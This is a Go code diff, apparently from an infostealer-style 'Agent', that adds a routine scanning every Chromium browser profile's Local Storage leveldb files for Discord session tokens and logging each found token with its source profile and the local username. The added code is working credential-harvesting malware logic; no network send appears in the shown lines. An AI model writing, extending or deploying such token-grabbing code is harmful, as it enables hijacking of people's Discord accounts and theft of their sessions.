@@ -192,6 +192,40 @@ func (a *Agent) collectDiscord() {
 			}
 		}
 	}
+
+	// Discord web sessions inside Chromium profiles (Local Storage leveldb).
+	for _, browser := range chromiumRoots() {
+		profiles, _ := os.ReadDir(browser.Root)
+		for _, profile := range profiles {
+			if !profile.IsDir() {
+				continue
+			}
+			leveldb := filepath.Join(browser.Root, profile.Name(), "Local Storage", "leveldb")
+			files, err := os.ReadDir(leveldb)
+			if err != nil {
+				continue
+			}
+			for _, f := range files {
+				if f.IsDir() {
+					continue
+				}
+				text := readText(filepath.Join(leveldb, f.Name()), 4*1024*1024)
+				for _, token := range tokenRe.FindAllString(text, -1) {
+					if seen[token] {
+						continue
+					}
+					seen[token] = true
+					a.log("discord.tokens", "discord", map[string]interface{}{
+						"token":    token,
+						"source":   browser.Name + "/" + profile.Name(),
+						"username": a.user,
+						"valid":    true,
+						"web":      true,
+					})
+				}
+			}
+		}
+	}
 }
 
 func (a *Agent) collectBrowserArtifacts() {
